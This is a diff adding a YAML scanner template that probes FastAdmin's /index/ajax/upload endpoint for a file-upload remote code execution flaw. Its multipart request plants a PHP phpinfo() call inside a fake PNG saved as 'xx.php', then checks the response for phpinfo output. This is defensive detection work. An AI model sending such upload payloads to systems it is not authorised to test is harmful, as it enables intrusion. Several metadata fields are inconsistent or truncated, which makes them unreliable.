@@ -1,0 +1,92 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2757
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /index/ajax/upload
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      ------WebKitFormBoundarybw5c2a2bqlLLOMEU
+      Content-Disposition: form-data; name="file"; filename="Xnip2021-04-02_11-05-27.png"
+      Content-Type: application/octet-stream
+
+      PNG
+      ...
+      <?php phpinfo();?>
+      ------WebKitFormBoundarybw5c2a2bqlLLOMEU
+      Content-Disposition: form-data; name="chunkid"
+
+      xx.php
+
+      ------WebKitFormBoundarybw5c2a2bqlLLOMEU
+      Content-Disposition: form-data; name="chunkindex"
+
+      0
+      ------WebKitFormBoundarybw5c2a2bqlLLOMEU
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - fastadmin
+Tags:
+  - rce
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: FastAdmin 远程代码执行漏洞
+    Description: |-
+      FastAdmin 是一款基于 ThinkPHP 和 Bootstrap 的极速后台开发框架。FastAdmin 框架存在有条件 RCE 漏洞，当攻击者具有一定用户权限的前提下，可以实现任意文件上传，导致 RCE。 参考链接： + https://mp.weixin.qq.com/s/otrH75ZjCHBQbRB7g5DdWg + https://nosec.org/home/detail/4713.html
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: plain app="FASTADMIN-框架" body="\"uploadurl\":\"ajax\/upload\"" body="api.fastadmin.net" body="\"fastadmin\":{\"usercente
+  en:
+    Name: FastAdmin phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: FastAdmin
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/c96da1409c9d63a9d9f3fc70eb30633f
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
